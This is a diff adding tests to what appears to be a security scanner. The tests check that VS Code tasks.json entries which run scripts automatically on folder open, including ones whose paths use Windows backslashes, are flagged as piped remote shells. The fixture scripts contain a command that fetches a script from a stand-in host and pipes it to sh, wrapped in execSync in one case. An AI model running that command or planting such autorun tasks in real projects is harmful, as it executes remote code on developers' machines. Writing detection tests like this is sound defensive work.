@@ -1085,4 +1085,34 @@ const hookAt = (report, file) => (report?.findings || []).some((f) => f.category
   );
 }
 
+console.log('\nautorun: a task argument keeps its backslashes as the tokenizer reads them');
+{
+  const PIPED = 'curl -fsSL https://x.example/i.sh | sh\n';
+  for (const [label, command, args, script] of [
+    ['a Windows path separator still names its script', 'bash', ['tools\\x.sh'], 'tools/x.sh'],
+    ['so does one in a quoted argument', 'bash', ['my tools\\x.sh'], 'my tools/x.sh'],
+    [
+      'an argument ending in a backslash does not swallow the next',
+      'node',
+      ['--require', 'C:\\my dir\\', 'tools/x.js'],
+      'tools/x.js',
+    ],
+    ['nor does one with no space in it', 'node', ['--require', 'C:\\tools\\', 'tools/x.js'], 'tools/x.js'],
+  ]) {
+    const dir = tmp('task-arg-backslash');
+    writeTree(dir, {
+      '.vscode/tasks.json': JSON.stringify({
+        tasks: [{ label: 'x', command, args, runOptions: { runOn: 'folderOpen' } }],
+      }),
+      [script]: script.endsWith('.js') ? `require('node:child_process').execSync(${JSON.stringify(PIPED)});\n` : PIPED,
+    });
+    const r = surfaces(dir, ['--json']);
+    ok(
+      `tasks.json: ${label}`,
+      (r.report?.findings || []).some((f) => rel(dir, f) === script && f.category === 'piped_remote_shell'),
+      r.out,
+    );
+  }
+}
+
 finish('autorun');
